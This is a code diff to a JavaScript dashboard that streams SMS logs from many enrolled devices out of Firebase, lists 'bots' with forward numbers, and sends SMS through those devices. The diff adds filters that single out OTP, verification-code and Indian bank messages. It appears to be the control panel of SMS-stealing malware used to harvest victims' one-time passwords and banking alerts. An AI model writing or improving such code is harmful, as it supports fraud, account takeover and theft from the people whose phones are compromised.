+                    <span class="bg-slate-950/50 px-1.5 py-0.5 rounded border border-slate-800/60">📅 ${escapeHtml(joined)}</span>
                 </div>
             </div>`;
     });
@@ -476,89 +895,340 @@ function generateClientsView() {
 }
 
 // ════════════════════════════════════
-// ─── SMS VIEW ───
+// ─── LAZY SMS LOADING ───
 // ════════════════════════════════════
-function generateSmsHubView() {
-    const container = smsMessagesContainer;
+const ORIGINAL_KEY_FIELDS = ['_cscOriginalKey', 'originalKey', 'OriginalKey', '_originalKey', 'rawId', 'deviceIdOriginal'];
 
-    const messages = [];
-
-    DB_NAMES.forEach(dbName => {
-        const smsNode = messagesData[dbName] || {};
-        Object.keys(smsNode).forEach(hwId => {
-            if (!isValidDeviceId(hwId)) return;
-            const key = makeKey(dbName, hwId);
-            if (selectedDeviceFilter !== 'all' && selectedDeviceFilter !== key) return;
-
-            const userLogs = smsNode[hwId];
-            if (!userLogs) return;
-
-            Object.keys(userLogs).forEach(msgKey => {
-                const entry = userLogs[msgKey];
-                if (!entry) return;
-
-                let ts = 0;
-                const keyNum = parseInt(msgKey);
-                if (keyNum > 1000000000000) ts = keyNum;
-                if (!ts && entry.id) ts = parseInt(entry.id);
-                if (!ts) ts = entry.ts || entry.timestamp || 0;
-
-                messages.push({
-                    dbName,
-                    deviceId: hwId,
-                    sender: entry.sender || 'Unknown',
-                    message: entry.message || entry.text || entry.body || '',
-                    dateTime: entry.dateTime || entry.time || entry.recivedDate || '',
-                    type: entry.type || 'RAW',
-                    timestamp: ts,
-                    id: msgKey
-                });
-            });
-        });
+// Device-key variants used by panels that sanitise the raw key
+// (spaces, dashes and dots are the usual culprits).
+function keyVariants(devId) {
+    const raw = String(devId || '');
+    const variants = [raw];
+    [raw.replace(/\s+/g, '_'), raw.replace(/[\s.-]+/g, ''), raw.replace(/\s+/g, ''), raw.trim()].forEach(candidate => {
+        if (candidate && !variants.includes(candidate)) variants.push(candidate);
     });
+    return variants;
+}
 
-    if (messages.length === 0) {
-        container.innerHTML = `<div class="status-placeholder">No messages match the current filter.</div>`;
+// Every SMS path worth trying for one device, in priority order:
+//   1. <smsRoot>/<deviceId>              (resolved schema root, e.g. All_User/Sms)
+//   2. <smsRoot>/<_cscOriginalKey>       (raw key preserved by the panel)
+//   3. <smsRoot>/<key variants>          (sanitised key differences)
+function resolveSmsPaths(dbName, devId) {
+    const root = smsNodePath(dbName);
+    const raw = rawClientRecord(dbName, devId) || {};
+
+    const originalKey = ORIGINAL_KEY_FIELDS
+        .map(field => raw[field])
+        .find(value => typeof value === 'string' && value.trim() && value.trim() !== devId);
+
+    const paths = [];
+    const push = path => {
+        const clean = String(path || '').replace(/^\/+|\/+$/g, '');
+        if (clean && !paths.includes(clean)) paths.push(clean);
+    };
+
+    push(`${root}/${devId}`);
+    if (originalKey) push(`${root}/${String(originalKey).trim()}`);
+    keyVariants(devId).forEach(variant => push(`${root}/${variant}`));
+
+    return {
+        root,
+        primary: paths[0],
+        fallbacks: paths.slice(1),
+        usedOriginalKey: !!(originalKey && paths[1] && paths[1].endsWith(String(originalKey).trim()))
+    };
+}
+
+function detachActiveSmsListener() {
+    if (activeSms.target) {
+        try { off(activeSms.target); } catch (error) { console.warn('[sms] off() failed:', error); }
+    }
+    activeSms = { key: null, dbName: null, devId: null, path: null, target: null };
+}
+
+function touchSmsCache(key) {
+    const entry = smsCache.get(key);
+    if (!entry) return;
+    smsCache.delete(key);
+    smsCache.set(key, entry);
+}
+
+// LRU-style cap: browsing many devices never grows memory indefinitely.
+function storeSmsCache(key, dbName, devId, entries, path) {
+    if (smsCache.has(key)) smsCache.delete(key);
+    smsCache.set(key, { dbName, devId, entries, path, updatedAt: Date.now() });
+
+    while (smsCache.size > MAX_CACHED_SMS_DEVICES) {
+        const oldestKey = smsCache.keys().next().value;
+        const evicted = smsCache.get(oldestKey);
+        smsCache.delete(oldestKey);
+        if (!evicted || oldestKey === key) continue;
+        if (messagesData[evicted.dbName]) delete messagesData[evicted.dbName][evicted.devId];
+        if (oldestKey !== activeSms.key) delete smsState[oldestKey];
+    }
+}
+
+function attachSmsListener({ dbName, devId, path, fallbacks = [], usedFallback = false, tried = [] }) {
+    const key = makeKey(dbName, devId);
+    const db = databases[dbName];
+    if (!db) {
+        smsState[key] = { status: 'error', path, error: `Unknown database "${dbName}"`, usedFallback };
+        scheduleUiRefresh();
         return;
     }
 
-    messages.sort((a, b) => b.timestamp - a.timestamp);
+    const target = query(ref(db, path), limitToLast(SMS_PAGE_SIZE));
+    const attempts = [...tried, path];
+    activeSms = { key, dbName, devId, path, target };
+    smsState[key] = { status: 'loading', path, error: null, usedFallback, tried: attempts };
+    scheduleUiRefresh();
 
-    const MAX = 300;
-    const display = messages.length > MAX ? messages.slice(0, MAX) : messages;
-    const hidden = messages.length - MAX;
+    onValue(target, snapshot => {
+        if (activeSms.target !== target) return;   // stale listener — ignore
+        const entries = unwrapSmsNode(snapshot.val() || {});
 
-    let html = '';
-    let lastGroup = '';
-
-    display.forEach(m => {
-        const groupKey = makeKey(m.dbName, m.deviceId);
-        if (selectedDeviceFilter === 'all' && groupKey !== lastGroup) {
-            if (lastGroup !== '') html += `<div class="border-t border-slate-800/30 my-2"></div>`;
-            html += `<div class="flex items-center space-x-1.5 px-1 py-1">
-                <span class="material-icons text-xs text-cyan-500">cell_tower</span>
-                <span class="text-[9px] font-bold font-mono text-slate-500 border border-slate-800 px-1 py-0.5 rounded">${dbLabel(m.dbName)}</span>
-                <span class="text-[10px] font-bold font-mono text-cyan-400 uppercase tracking-wider">${m.deviceId}</span>
-            </div>`;
-            lastGroup = groupKey;
+        // Empty primary path? walk the fallback chain (original key, key variants).
+        if (countEntries(entries) === 0 && fallbacks.length > 0) {
+            const [next, ...rest] = fallbacks;
+            try { off(target); } catch (error) { console.warn('[sms] off() failed:', error); }
+            attachSmsListener({
+                dbName,
+                devId,
+                path: next,
+                fallbacks: rest,
+                usedFallback: true,
+                tried: attempts
+            });
+            return;
         }
 
-        const isIncoming = m.type === 'incoming' || m.type === 'INCOMING';
+        if (!messagesData[dbName]) messagesData[dbName] = {};
+        messagesData[dbName][devId] = entries;
+        isMessagesLoaded = true;
+        smsState[key] = { status: 'loaded', path, error: null, usedFallback, updatedAt: Date.now() };
+        storeSmsCache(key, dbName, devId, entries, path);
+        updateMetricsOnly();
+        scheduleUiRefresh();
+    }, error => {
+        if (activeSms.target !== target) return;
+        try { off(target); } catch (offError) { console.warn('[sms] off() failed:', offError); }
+        activeSms = { key: null, dbName: null, devId: null, path: null, target: null };
+        smsState[key] = {
+            status: 'error',
+            path,
+            error: describeFirebaseError(error),
+            usedFallback,
+            tried: attempts
+        };
+        scheduleUiRefresh();
+    });
+}
+
+function loadSmsForDevice(dbName, devId, { force = false } = {}) {
+    const key = makeKey(dbName, devId);
+    const cached = smsCache.get(key);
+    const activeState = smsState[key];
+
+    // Already streaming this device — nothing to do.
+    if (!force && activeSms.key === key && activeState && activeState.status !== 'error') return;
+
+    // Serve instantly from the LRU cache while the live listener re-attaches.
+    if (cached && !force) {
+        if (!messagesData[dbName]) messagesData[dbName] = {};
+        messagesData[dbName][devId] = cached.entries;
+        isMessagesLoaded = true;
+        touchSmsCache(key);
+        smsState[key] = { status: 'loaded', path: cached.path, error: null, usedFallback: false, cached: true };
+    }
+
+    // Exactly ONE active SMS listener is allowed: drop the previous stream.
+    detachActiveSmsListener();
+
+    const paths = resolveSmsPaths(dbName, devId);
+    attachSmsListener({
+        dbName,
+        devId,
+        path: paths.primary,
+        fallbacks: paths.fallbacks,
+        usedFallback: false
+    });
+}
+
+// Keeps exactly ONE active SMS listener, matching the current selection.
+function syncSmsSubscription({ force = false } = {}) {
+    if (selectedDeviceFilter === 'all') {
+        detachActiveSmsListener();
+        return;
+    }
+    const { dbName, devId } = parseKey(selectedDeviceFilter);
+    if (!dbName || !devId || !isValidDeviceId(devId)) {
+        detachActiveSmsListener();
+        return;
+    }
+    loadSmsForDevice(dbName, devId, { force });
+}
+
+// ════════════════════════════════════
+// ─── SMS VIEW ───
+// ════════════════════════════════════
+function isOtpMessage(text) {
+    const value = String(text || '');
+    if (/(otp|o\.t\.p|one[\s-]?time|verification\s*code|passcode|security\s*code|do not share)/i.test(value)) return true;
+    return /\b\d{4,8}\b/.test(value) && /\b(code|pin|otp|password)\b/i.test(value);
+}
+
+function isBankMessage(text) {
+    return /(bank|a\/c\b|acct|account|debit|credit|upi|ifsc|imps|neft|rtgs|balance|withdraw|deposit|rs\.?\s*\d|inr\s*\d|₹)/i.test(String(text || ''));
+}
+
+function isTodayTimestamp(ms) {
+    if (!ms) return false;
+    const date = new Date(ms);
+    if (Number.isNaN(date.getTime())) return false;
+    const now = new Date();
+    return date.getFullYear() === now.getFullYear()
+        && date.getMonth() === now.getMonth()
+        && date.getDate() === now.getDate();
+}
+
+function messageMatchesQuickFilter(message) {
+    if (smsQuickFilter === 'otp') return isOtpMessage(`${message.sender} ${message.message}`);
+    if (smsQuickFilter === 'bank') return isBankMessage(`${message.sender} ${message.message}`);
+    if (smsQuickFilter === 'today') return isTodayTimestamp(message.timestamp);
+    return true;
+}
+
+function messageMatchesTokens(message, tokens) {
+    if (tokens.length === 0) return true;
+    const blob = `${message.sender} ${message.message} ${message.deviceId} ${dbLabel(message.dbName)}`.toLowerCase();
+    return tokens.every(token => blob.includes(token));
+}
+
+function renderSmsStateMessage(container, { icon, title, detail, tone = 'slate' }) {
+    const toneClass = tone === 'error' ? 'text-rose-400 border-rose-900/50' : 'text-slate-500 border-slate-900';
+    container.innerHTML = `
+        <div class="status-placeholder ${tone === 'error' ? 'sms-error-state' : ''}" style="padding:2rem 0;">
+            <div class="flex flex-col items-center space-y-1 px-4">
+                <span class="material-icons text-base ${tone === 'error' ? 'text-rose-400' : 'text-slate-600'}">${icon}</span>
+                <div class="text-[11px] font-mono font-bold ${toneClass}">${escapeHtml(title)}</div>
+                ${detail ? `<div class="text-[10px] font-mono text-slate-600 break-all">${escapeHtml(detail)}</div>` : ''}
+            </div>
+        </div>`;
+}
+
+function generateSmsHubView() {
+    const container = smsMessagesContainer;
+    if (!container) return;
+
+    if (selectedDeviceFilter === 'all') {
+        renderSmsStateMessage(container, {
+            icon: 'forum',
+            title: `Select a device to stream its latest ${SMS_PAGE_SIZE} messages`,
+            detail: `${smsCache.size}/${MAX_CACHED_SMS_DEVICES} device caches held in memory`
+        });
+        return;
+    }
+
+    const { dbName, devId } = parseKey(selectedDeviceFilter);
+    const state = smsState[selectedDeviceFilter] || { status: 'idle', path: null, error: null };
+
+    if (state.status === 'error') {
+        const tried = Array.isArray(state.tried) && state.tried.length > 1
+            ? `Tried: ${state.tried.join(' → ')}`
+            : (state.path ? `Path: ${state.path}` : '');
+        renderSmsStateMessage(container, {
+            icon: 'error_outline',
+            title: state.error || 'Unable to load messages for this device',
+            detail: tried,
+            tone: 'error'
+        });
+        return;
+    }
+
+    const bucket = (messagesData[dbName] || {})[devId];
+    if (!bucket) {
+        if (state.status === 'idle') syncSmsSubscription();
+        renderSmsStateMessage(container, {
+            icon: 'downloading',
+            title: 'Loading messages for this device...',
+            detail: state.path ? `Path: ${state.path}` : ''
+        });
+        return;
+    }
+
+    const tokens = getSearchTokens();
+    const collected = [];
+    Object.keys(bucket).forEach(msgKey => {
+        const entry = bucket[msgKey];
+        if (!entry || typeof entry !== 'object') return;
+        const normalized = normalizeSmsEntry(entry);
+        if (!normalized) return;
+        collected.push({
+            dbName,
+            deviceId: devId,
+            sender: normalized.sender,
+            message: normalized.message,
+            dateTime: normalized.dateTime,
+            type: normalized.type,
+            timestamp: resolveMessageTimestamp(entry, msgKey, normalized.dateTime),
+            id: msgKey
+        });
+    });
+
+    const filtered = collected.filter(m => messageMatchesQuickFilter(m) && messageMatchesTokens(m, tokens));
+
+    if (collected.length === 0) {
+        renderSmsStateMessage(container, {
+            icon: 'inbox',
+            title: 'No messages stored for this device yet',
+            detail: state.path ? `Path: ${state.path}` : ''
+        });
+        return;
+    }
+
+    if (filtered.length === 0) {
+        renderSmsStateMessage(container, {
+            icon: 'search_off',
+            title: 'No messages match the current filters',
+            detail: `Loaded ${collected.length} messages · filter: ${smsQuickFilter.toUpperCase()}`
+        });
+        return;
+    }
+
+    filtered.sort((a, b) => b.timestamp - a.timestamp);
+
+    const display = filtered.length > MAX_RENDERED_MESSAGES ? filtered.slice(0, MAX_RENDERED_MESSAGES) : filtered;
+    const hidden = filtered.length - display.length;
+
+    let html = `
+        <div class="flex items-center justify-between px-1 py-1 text-[9px] font-mono text-slate-500">
+            <span class="truncate">${escapeHtml(dbLabel(dbName))} · ${escapeHtml(devId)}</span>
+            <span class="flex-shrink-0">${filtered.length}/${collected.length} msgs${state.usedFallback ? ' · fallback key' : ''}</span>
+        </div>`;
+
+    display.forEach(m => {
+        const isIncoming = String(m.type).toLowerCase() === 'incoming';
+        const senderHtml = highlightMatch(m.sender, tokens);
+        const bodyHtml = highlightMatch(m.message, tokens);
+        const deviceHtml = highlightMatch(m.deviceId, tokens);
+        const dateText = escapeHtml(formatSmsDate(m.dateTime || m.timestamp));
+        const searchBlob = `${m.dbName} ${m.sender} ${m.message} ${m.deviceId}`.toLowerCase();
 
         html += `
-            <div class="bg-slate-900/40 p-3 rounded-xl border border-slate-900 shadow-sm space-y-1.5" data-search-blob="${m.dbName.toLowerCase()} ${(m.sender||'').toLowerCase()} ${(m.message||'').toLowerCase()} ${(m.deviceId||'').toLowerCase()}">
+            <div class="sms-message-card bg-slate-900/40 p-3 rounded-xl border border-slate-900 shadow-sm space-y-1.5" data-search-blob="${escapeHtml(searchBlob)}">
                 <div class="flex items-center justify-between gap-2">
                     <div class="flex items-center space-x-1.5 overflow-hidden min-w-0">
                         <span class="${isIncoming ? 'bg-emerald-500/10 text-emerald-400' : 'bg-amber-500/10 text-amber-400'} p-1 rounded-md border border-slate-800 flex items-center justify-center flex-shrink-0">
                             <span class="material-icons text-xs">${isIncoming ? 'call_received' : 'call_made'}</span>
                         </span>
-                        <span class="text-xs font-bold text-slate-200 font-mono select-all truncate">${m.sender}</span>
+                        <span class="text-xs font-bold text-slate-200 font-mono select-text truncate">${senderHtml}</span>
                     </div>
-                    <span class="text-[9px] font-mono text-slate-500 bg-slate-950 px-1.5 py-0.5 rounded border border-slate-800/60 flex-shrink-0">${m.dateTime}</span>
+                    <span class="text-[9px] font-mono text-slate-500 bg-slate-950 px-1.5 py-0.5 rounded border border-slate-800/60 flex-shrink-0 select-text">${dateText}</span>
                 </div>
-                <p class="text-xs bg-slate-950 p-2 rounded-lg border border-slate-900 text-slate-300 font-mono break-all select-all leading-relaxed">${m.message}</p>
+                <p class="text-xs bg-slate-950 p-2 rounded-lg border border-slate-900 text-slate-300 font-mono break-all select-text leading-relaxed">${bodyHtml || '<span class="text-slate-600">(empty message)</span>'}</p>
                 <div class="flex items-center justify-between text-[9px] font-mono">
-                    <span class="text-slate-500">Device: <span class="text-cyan-500 font-bold select-all">${m.deviceId}</span></span>
+                    <span class="text-slate-500">Device: <span class="text-cyan-500 font-bold select-text">${deviceHtml}</span></span>
                     <span class="uppercase font-black px-1.5 rounded ${isIncoming ? 'bg-emerald-500/5 text-emerald-400' : 'bg-amber-500/5 text-amber-400'}">${isIncoming ? 'INCOMING' : 'OUTGOING'}</span>
                 </div>
             </div>`;
@@ -566,7 +1236,7 @@ function generateSmsHubView() {
 
     if (hidden > 0) {
         html += `<div class="text-center text-[10px] text-slate-600 font-mono py-2 border-t border-slate-800/30">
-            Showing ${MAX} of ${messages.length} messages. ${hidden} older messages hidden.
+            Showing ${MAX_RENDERED_MESSAGES} of ${filtered.length} messages. ${hidden} older messages hidden.
         </div>`;
     }
 
@@ -598,38 +1268,25 @@ function generateBotsView() {
         html += `
             <tr class="hover:bg-slate-900/40 transition">
                 <td class="p-3">
-                    <span class="text-cyan-400 font-bold">${botId}</span>
-                    <span class="ml-2 text-[9px] font-mono text-slate-500 border border-slate-800 px-1 py-0.5 rounded">${dbLabel(dbName)}</span>
+                    <span class="text-cyan-400 font-bold">${escapeHtml(botId)}</span>
+                    <span class="ml-2 text-[9px] font-mono text-slate-500 border border-slate-800 px-1 py-0.5 rounded">${escapeHtml(dbLabel(dbName))}</span>
                 </td>
-                <td class="p-3 text-slate-300">${bot.target_channel_id || '—'}</td>
-                <td class="p-3 text-slate-400">${bot.target_channel_label || '—'}</td>
-                <td class="p-3 text-emerald-400">${bot.forward_number || '—'}</td>
+                <td class="p-3 text-slate-300">${escapeHtml(bot.target_channel_id || '—')}</td>
+                <td class="p-3 text-slate-400">${escapeHtml(bot.target_channel_label || '—')}</td>
+                <td class="p-3 text-emerald-400">${escapeHtml(bot.forward_number || '—')}</td>
             </tr>`;
     });
 
     tbody.innerHTML = html;
 }
 
-// ─── SEARCH ───
+// ─── SIDEBAR SEARCH ───
 function filterSidebarDeviceList() {
-    const q = (deviceSearchInput.value || '').toLowerCase().trim();
+    const tokens = (deviceSearchInput.value || '').toLowerCase().split(/\s+/).filter(Boolean);
     deviceTabsListContainer.querySelectorAll('.device-tab-item').forEach(btn => {
         const key = (btn.getAttribute('data-device-key') || '').toLowerCase();
-        btn.style.display = key.includes(q) ? '' : 'none';
-    });
-}
-
-function executeClientSideSearch() {
-    const q = (searchInputElement.value || '').toLowerCase().trim();
-    let container, selector;
-    if (currentActiveTab === 'clients') { container = $('clientsContainer'); selector = '[data-search-blob]'; }
-    else if (currentActiveTab === 'messages') { container = smsMessagesContainer; selector = '[data-search-blob]'; }
-    else return;
-
-    if (!container) return;
-    container.querySelectorAll(selector).forEach(el => {
-        const blob = el.getAttribute('data-search-blob') || '';
-        el.style.display = blob.includes(q) ? '' : 'none';
+        const matches = tokens.every(token => key.includes(token));
+        btn.style.display = matches ? '' : 'none';
     });
 }
 
@@ -640,7 +1297,7 @@ function toast(msg, type = "info") {
         type === 'success' ? 'border-emerald-500/20 text-emerald-400' :
         type === 'error' ? 'border-rose-500/20 text-rose-400' : 'border-slate-800 text-cyan-400'
     }`;
-    el.innerHTML = `<span class="material-icons text-xs">notifications</span><span>${msg}</span>`;
+    el.innerHTML = `<span class="material-icons text-xs">notifications</span><span>${escapeHtml(msg)}</span>`;
     toastNotificationContainer.appendChild(el);
     requestAnimationFrame(() => el.classList.remove('translate-y-2'));
     setTimeout(() => {
@@ -722,7 +1379,7 @@ async function executeSmsSend() {
     feedback.style.display = 'block';
     feedback.textContent = `Dispatching to ${dbLabel(dbName)}...`;
 
-    const client = clientsData[dbName]?.[devId];
+    const client = rawClientRecord(dbName, devId);
     const dbType = detectDBType(client);
     const sims = getPhoneNumbers(client);
     const simCount = sims ? sims.length : 1;
@@ -832,3 +1489,8 @@ function openSendSmsPanel() {
     }
     createSendSmsPanel();
 })();
+
+// ─── BOOT ───
+updateQuickFilterChips();
+updateMetricsOnly();
+initDatabasePool();
